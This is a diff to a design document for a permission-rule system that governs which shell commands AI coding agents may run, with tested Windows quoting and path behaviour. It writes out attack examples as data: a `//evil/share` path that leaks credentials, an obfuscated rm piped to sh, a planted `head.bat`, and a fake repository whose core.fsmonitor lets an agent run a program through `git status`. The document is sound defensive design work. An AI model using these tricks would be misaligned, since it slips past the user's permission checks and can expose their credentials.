@@ -12,6 +12,7 @@ What was looked at:
 - the source of codex-acp 2.12.0 and of the Rust crate `shlex` 2.0.1;
 - bash 5.3, zsh, PowerShell 7.7 on Linux, and Git 2.53, each run on harmless examples;
 - Microsoft's documents for `cmd` and for Windows PowerShell 5.1, neither of which could be run here;
+- on Windows 10.0.26300, with no agent (task 5.2, 2027-01-01): `cmd /c`, PowerShell 5.1.26100 and 7.6.11, and Git Bash 5.3.15, each run on harmless examples. What was found there is marked *(run on Windows)*;
 - the source of MSYS2's runtime 3.5.7, of which Git Bash's is a build, for how it starts a program and reads a path.
 
 What is from documents or memory only is marked *(not run)*. No decision to allow rests on one of those alone.
@@ -116,7 +117,8 @@ With `Shell::PowerShell` **and** a Windows session, a `\` may stand in a word af
 | Attack | What was found | So |
 | --- | --- | --- |
 | `a\;b`, `a\"b"` | PowerShell divides at the `;` into `a\` and `b`, and the `"` opens a text | the division and the quotes are read as if the `\` were a letter |
-| `"C:\a b\" x` | PowerShell 7 passes `C:\a b\` and `x`. 5.1 builds the command line without doubling the last `\`, so the program sees one argument, `C:\a b" x` *(documented as `Legacy` passing, not run)*. 7 does the same for `.bat` and `.cmd` files | a **quoted** word that ends in `\` isn't simple |
+| `"C:\a b\" x` | PowerShell 7 passes `C:\a b\` and `x`. 5.1 builds the command line without doubling the last `\`, so a native program sees one argument, `C:\a b" x` *(run on Windows)*. 7 is documented to do the same for `.bat` and `.cmd` files *(not run)* | a **quoted** word that ends in `\` isn't simple |
+| `"C:\ab\" x`, `"C:\a b\\" x` | The first, with no space in it, is right in 5.1 and 7. The second is right in 5.1, and 7 keeps both `\` *(run on Windows)* | refused all the same, as above: one rule for both versions |
 | `C:\a\ x`, bare | no quotes are added to it, so nothing is joined | simple |
 | `\\server\share`, `\\?\C:\a`, `\\.\pipe\a`, `--to=\\server\a`, `\/server/a`, `/\server\a` | `?` is refused already. A share makes Windows log on to a server that the agent names, and it may stand after a sign, or with either divider | two dividers side by side aren't simple in any shell on Windows, as below |
 | `sub\x` as the program | PowerShell looks for the module `sub` | no `\` in the first word |
@@ -136,19 +138,31 @@ With `Shell::Bash` **and** a Windows session, a `\` may stand in a word in **dou
 | `"a\$b"`, ``"a\`b"`` | an escape | refused, as above, and by the alphabet |
 | `"C:\.git"`, `"a\_b"`, `"a\-b"` | bash keeps the `\` here too | refused all the same: letters and digits are what the user decided |
 | `'C:\a'` in single quotes | every character stands for itself, so it is as safe | refused: no captured command of bash has one, and a second form is one more to attack |
-| A native Windows program | MSYS2's runtime writes the command line (`winf.cc`, read): an argument with a space or a quote stands in quotes, a `\` is doubled only before a `"` or at the argument's end, and every other one is left alone. Windows' own reading undoes just that | the program gets the text that the rule saw. Our word has no `"` and doesn't end in `\` |
+| A native Windows program | MSYS2's runtime writes the command line (`winf.cc`, read): an argument with a space or a quote stands in quotes, a `\` is doubled only before a `"` or at the argument's end, and every other one is left alone. Windows' own reading undoes just that. `"C:\a\b"` arrives unchanged *(run on Windows)* | the program gets the text that the rule saw. Our word has no `"` and doesn't end in `\` |
 | The same, and the runtime's change of Unix paths | `C:\a`, `\a\b`, and `x\y` are copied as they are (`msys2_path_conv.cc`, read). `/c\w` starts with a `/` and is converted | `/c\w` isn't the drive `C:` (decision 4) |
-| A `.bat` or `.cmd` file | `cmd` reads the line again, and a `\` is nothing to it *(not run)* | nothing new |
-| An MSYS program (`ls`, `grep`) | the runtime hands it the list of arguments itself, not a command line *(from memory, not run)*. It reads `C:\a` as a Windows path (`path.cc`, read) | the same text again |
+| `'/\HOST/share/x'`, `"/\HOST/share/x"` | a native program gets `//HOST/share/x`, and `cygpath -w` makes `\\HOST\share\x` of it *(run on Windows, in single quotes)*. So it is a share, though the `\` stands before a letter. Bare, bash takes the `\` away | refused in any quotes, in double quotes by the two dividers alone (below) |
+| A `.bat` or `.cmd` file | `cmd` reads the line again, and `"C:\a\b"` arrives unchanged *(run on Windows, with a `.bat`)* | nothing new |
+| An MSYS program (`ls`, `grep`) | `printf` gets `"C:\a\b"` unchanged *(run on Windows)*. It reads `C:\a` as a Windows path (`path.cc`, read) | the same text again |
 | `printf "\x72\x6d" \| sh`, `echo -e "\n"`, `grep "\bx"` | the program reads the `\` in its own way, after the shell | the rule's author left the arguments of `printf` and `sh` open. The text is still the one that the rule saw |
-| How the whole text reaches `bash.exe` | Claude's program starts it by a Windows command line, whose rules are as above. Its captures have such a path, and `ls` found the file | nothing that is new with a `\`. Task 5.2 looks at it |
+| How the whole text reaches `bash.exe` | Claude's program starts it by a Windows command line, whose rules are as above. Its captures have such a path, and `ls` found the file | nothing that is new with a `\` |
 | On Linux | `"a\b"` is a name with a `\` in it | Windows sessions only |
 
 In `Unknown` nobody knows, so there every `\` stays refused.
 
 #### Two dividers side by side, on Windows
 
-`Get-Content //evil/share/x` has no `\`, was simple, and makes Windows sign in to `evil` with the user's credentials *(not run)*. For Claude a rule `runs("Get-Content")` allowed it before this change, and taking Codex's wrapper off allowed it for Codex too (the security review). So **on a Windows host, in every shell, a word with two dividers side by side, in any mix of `/` and `\`, isn't simple**, wherever they stand: `//evil/x`, `//evil\x`, `-Path://evil/x`, and `a//b`. This takes away something that a rule allowed for Claude, which is meant.
+`Get-Content //evil/share/x` has no `\`, was simple, and would make Windows sign in to `evil` with the user's credentials. For Claude a rule `runs("Get-Content")` allowed it before this change, and taking Codex's wrapper off allowed it for Codex too (the security review). So **on a Windows host, in every shell, a word with two dividers side by side, in any mix of `/` and `\`, isn't simple**, wherever they stand: `//evil/x`, `//evil\x`, `-Path://evil/x`, and `a//b`. This takes away something that a rule allowed for Claude, which is meant.
+
+What each makes of them *(run on Windows, with the computer's own name for `HOST`)*:
+
+| Written | `Get-Content` in 5.1 and 7 | Git Bash | `type` in `cmd` |
+| --- | --- | --- | --- |
+| `//HOST/share/x` | kept: a share | a share, by `cygpath -w` | a syntax error, as for any `/` |
+| `-Path://HOST/share/x` | kept: a share | not run | the same |
+| `/\HOST/share/x` | `C:\HOST\share\x`, a local path | in quotes a share. Bare, the `\` goes | the same |
+| `a//b` | a local path | not run | the same |
+
+These are the paths that the programs named in their messages. **They don't prove that Windows looked for another computer, or signed in to one**: that is from its documents, and *not run*. So two of the forms are refused in PowerShell without need, `/\HOST` and `a//b`. One rule for every shell is simpler, and what another program makes of them isn't known.
 
 - **A URL stays simple.** The `//` right after a scheme doesn't count. A scheme is two ASCII letters or more and a `:`, and starts the word or follows a `=` (`https://a`, `--url=https://a`). One letter is a drive, and `-Path:` doesn't start with a letter.
 - **`file:` is no scheme here**, since `file://evil/x` names another computer's share.
@@ -165,7 +179,7 @@ So does what a suggestion takes away. `cargo test` with short arguments is offer
 
 `path.rs` already reads both dividers, either case of a drive's letter and of ASCII names, and refuses streams, devices, and short names. What was missing:
 
-- **`/c/a/b` in Git Bash.** With `Shell::Bash` and a Windows session, `/x/NAME…`, where `x` is one letter, is the drive `X:`. Claude's captures have `cd /c/Users/… && python -m unittest 2>&1`.
+- **`/c/a/b` in Git Bash.** With `Shell::Bash` and a Windows session, `/x/NAME…`, where `x` is one letter, is the drive `X:`. `/c/Windows` arrives as `C:/Windows` at a native program and at a `.bat`, and unchanged at an MSYS one, which reads it as the same place *(run on Windows)*. Claude's captures have `cd /c/Users/… && python -m unittest 2>&1`.
 - **The words that `runs` compares.** They were compared as written only.
 
 | Written | On a Windows session | On a Linux session |
@@ -214,14 +228,14 @@ Every change here can only turn a No into a Yes or a doubt for a `deny` or an `a
 
 Each sign, and what was found:
 
-| Written | bash, zsh | PowerShell | `cmd` *(not run)* | So |
+| Written | bash, zsh | PowerShell | `cmd` *(not run, but where it says so)* | So |
 | --- | --- | --- | --- | --- |
-| `a && b`, `a \|\| b` | as expected | 7: as expected. 5.1: a syntax error, and nothing runs | as expected | divided |
+| `a && b`, `a \|\| b` | as expected | 7: as expected. 5.1: `&&` is a syntax error, and nothing runs *(run on Windows)* | as expected | divided |
 | `a \| b` | as expected | as expected | as expected | divided |
-| `a; b` | two commands | two | `a` with the argument `b`: `;` divides arguments | divided, with a second reading |
-| a line break | two | two | not documented for `cmd /c` | divided, with the same second reading |
+| `a; b` | two commands | two | **one command**: `echo one; echo two` prints `one; echo two` *(run on Windows)* | divided, with a second reading |
+| a line break | two | two | **only the first line runs**, and the rest is dropped, with `\n` and with `\r\n` *(run on Windows)* | divided, with the same second reading |
 | `a x,\nb` | two | **one command**, `a x, b` (run). In `a x,\nb\nc` that is the first two lines and not the third, which is neither reading | not known | a part that ends in `,` before a line break refuses |
-| `\r\n` | **the `\r` stays in the word before it**: `echo a\r\n` prints `a\r` | two | not known | any `\r` refuses |
+| `\r\n` | **the `\r` stays in the word before it**: `echo a\r\n` prints `a\r` | two | only the first line, as above | any `\r` refuses |
 | `a & b`, `a &` | runs `a` in the background | the same | two commands | refuses |
 | `\|&`, `&>`, `&&&`, `\|\|\|`, `;;` | a sign of its own, or an error | an error | not known | each leaves a single `&` or an empty part, which refuses |
 | `a 2>&1 && b`, `a 2>&1 \| b` | `2>&1` belongs to `a` | the same | the same | taken at the end of any part |
@@ -229,7 +243,7 @@ Each sign, and what was found:
 | `a &&`, `\| a`, `a \|` | an error, or goes on in the next line | the same | not known | an empty part refuses |
 | `a &&\nb`, a blank line, a last line break | differs: PowerShell reads `a\n\| b` as a pipe, and bash as an error | | | an empty part refuses |
 
-**The second reading.** A text with `;` or a line break also counts as the text with a space in their place and without a `2>&1` before them, divided at the other signs. Both readings have to be allowed. The proposal said that a line break ends the text for `cmd`. Nothing in Microsoft's documents says so, and with the second reading nothing rests on it: `cmd` runs the first part, all parts, or one joined command, and the rules allow each.
+**The second reading.** A text with `;` or a line break also counts as the text with a space in their place and without a `2>&1` before them, divided at the other signs. Both readings have to be allowed. A line break ends the text for `cmd` *(run on Windows)*, though Microsoft's documents don't say so. Nothing rests on it: `cmd` runs the first line, all lines, or one joined command, and the rules allow each. In `cmd` the `;` itself may stay in the text that the program gets (`echo` prints it), and the second reading has a space there. That changes only the end of a word, and no rule's words end in a `;`.
 
 The second reading stays when the shell is known to be PowerShell or bash. No capture needs it gone: of the two captured Codex commands with a `;` and no other trouble, `runs("Get-Content")` and `runs("Set-Content")` allow both readings. It costs only rules that name a part exactly.
 
@@ -314,7 +328,7 @@ New is what `runs` says for the whole text of a divided command: Yes when it is 
 | --- | --- |
 | only `&&` and `\|` | `There(DIR)`: if the `cd` fails, the part doesn't run (checked in bash and PowerShell 7) |
 | a `\|\|`, a `;`, or a line break | `Either`: the session's own or `DIR`. Every check has to hold for both |
-| anything, with an unknown shell on Windows | `Either`: `cmd` needs `/d` for another drive and may read `/a` as a switch *(not run)*, and then goes on where it was |
+| anything, with an unknown shell on Windows | `Either`: `cmd` goes to a whole path written with `/` on the same drive, and says nothing *(run on Windows)*. By its documents it needs `/d` for another drive, and then goes on where it was *(not run: that computer has one drive)* |
 
 When `DIR` is the session's directory and the request names no other, `.directory` stays as it was sent, mostly `null`. So the rule that the editor makes for an exact command (`.directory == null and .cwd == "/w"`) goes on matching its part after `cd /w &&`.
 
@@ -396,7 +410,25 @@ What an agent can still do needs a write outside the project, and so a rule, a p
 
 **None is taken that the repository's main checkout is in.** Hardly anybody has one there, and a made-up one is the worst case: with one `.git` file in `/home/u`, every project below it would count. It is the main checkout that is compared, and not the session's directory: a session in `/v/fix/.claude/worktrees/b` has the true worktree `/v/fix` around it. A bare repository has no main checkout, so nothing is refused there, and a directory beside the project can still be made one.
 
-Such a directory gains the agent more than a `cd`. Each part that runs there still needs its rule, and Brindle's own files stay a person's, but the directory decides what some of those parts do: `cargo test` runs the `build.rs` that is there, and `git status` a program that the `config` of a repository there names. That isn't only so for a worktree. A directory that the agent made up inside the project, as a bare repository with no hidden name on the way, does the same by `cd /w/evil && git status` (finding 1 of the security review; what comes of it is open). A rule for `git worktree` or `git init` lets the agent choose where its other rules count, and `docs/permission-rules.md` is to say so (decision 12).
+Such a directory gains the agent more than a `cd`. Each part that runs there still needs its rule, and Brindle's own files stay a person's, but the directory decides what some of those parts do: `cargo test` runs the `build.rs` that is there, and `git status` a program that the `config` of a repository there names. A rule for `git worktree` or `git init` lets the agent choose where its other rules count, and `docs/permission-rules.md` is to say so (decision 12).
+
+**A repository that the agent made up in the project** (finding 1 of the security review). With `runs("git status")` and `.kind == "edit" and inside(.cwd)`, an agent writes `/w/evil/{HEAD,config,objects,refs}`, whose `config` names a program as `core.fsmonitor`, and asks for `cd /w/evil && git status`. Both are allowed, and Git runs the program. Codex could do it before this change, by naming `/w/evil` as the command's directory. For Claude it is new.
+
+**The user decided on 2027-01-01: keep it, and document it.** A `cd` to any directory of the project or of a worktree stays free, with no hidden name on the way. `docs/permission-rules.md` and the README say what a rule for `git status` allows then, and name Git's own remedy, `git config --global safe.bareRepository explicit`. *Not taken:* a free `cd` to the top of the project and of a worktree only, which loses `cd /w/src && make`; and `runs` in doubt for `git` below a top.
+
+Checked with Git 2.53 in a home of its own, each with a `config` that names a program:
+
+| The folder | `git status`, `git diff` by default | With `explicit` |
+| --- | --- | --- |
+| is laid out as a repository itself (`HEAD`, `config`, …), and a folder below it | the program runs | refused: `cannot use bare repository` |
+| has a `.git` folder with such a `config` | runs | **runs** |
+| has a `.git` file that names such a folder, also one by `git init --separate-git-dir=store evil` | runs | **runs** |
+| is a worktree of a bare repository that is called `repo.git`, by that one's `config` | runs | **runs** |
+| is the project's top with its own `.git`, and `HEAD`, `config`, … beside it | nothing runs: `.git` counts first | the same |
+
+A repository's own `config` can't turn the setting off. Real worktrees, also of a bare repository, go on working, and inside a bare repository Git then wants `--git-dir`. The setting is from Git 2.38.
+
+So the setting closes only the first row. The second and the third need a `.git` in the folder. `inside(.cwd)` refuses to let an agent write one, since the name is hidden, but `.kind == "edit"` alone, `runs("cp")`, `runs("mv")`, and `runs("git init")` allow it. With `--separate-git-dir` the `config` is then in a folder with a plain name, which `inside` lets the agent edit. The documents say all of this, and a test holds the half that rules decide (`a_rule_for_git_status_reaches_a_repository_that_an_agent_made_up`).
 
 Inside the project an agent can make a directory with a hidden name on the way count, such as `/w/.git/hooks`. It writes there anyway.
 
@@ -423,7 +455,7 @@ After a `|` only, as the part's first word exactly, with nothing but these:
 
 `N` is 1 to 9 digits. A last `2>&1` is taken. A number alone is **a file's name**: `tail 20` and `wc -l 5` look for files called `20` and `5` (checked), so a bare number counts only right after `-n` or `-c`. Not taken: `tail +5`, which is a file in newer versions; `-f`, `-F`, `--follow`, and `--pid`, which never end; and `--files0-from`, which reads files.
 
-**Not in an unknown shell on Windows.** Windows has none of the three, and `cmd` looks in the current directory first *(not run)*, so `cargo test | head -5` may run a `head.bat` that an allowed edit wrote. Beside a rule by a bare name that is nothing new: the agent could write a `cargo.bat` (README, "What isn't protected"). It is beside one that names its program by its whole path. So there the three need a rule as any command does. PowerShell and bash don't look in the current directory. In the captures this is every agent but Claude and Codex on Windows.
+**Not in an unknown shell on Windows.** Windows has none of the three, and `cmd` runs a `head.bat` of the current directory for `head` *(run on Windows)*, so `cargo test | head -5` may run one that an allowed edit wrote. Beside a rule by a bare name that is nothing new: the agent could write a `cargo.bat` (README, "What isn't protected"). It is beside one that names its program by its whole path. So there the three need a rule as any command does. PowerShell 5.1 and 7 don't find it, and Git Bash runs its own `/usr/bin/head` *(run on Windows)*. In the captures this is every agent but Claude and Codex on Windows.
 
 ### 9. The outcome, the log, and the protocol
 
@@ -513,6 +545,7 @@ The rules this rests on: `fcis R1`–`R3` (pure decisions, time and files given 
 1. **Where a rule's words stand (G50).** Always on their own line below the call's title, also in a wide zone and with a single rule, wrapping over as many lines as they need (decision 10).
 2. **A command whose own directory is a worktree.** It counts for `runs`, as `cd WORKTREE && …` does (decision 7).
 3. **`"C:\a\b"` in Claude's Bash on Windows.** Taken: in double quotes, before a letter or a digit only (decision 3).
+4. **A made-up repository below the top, and a rule for `git status`** (asked after the security review). The free `cd` stays, and the documents tell of the risk and of `safe.bareRepository` (decision 7).
 
 ## Risks / Trade-offs
 
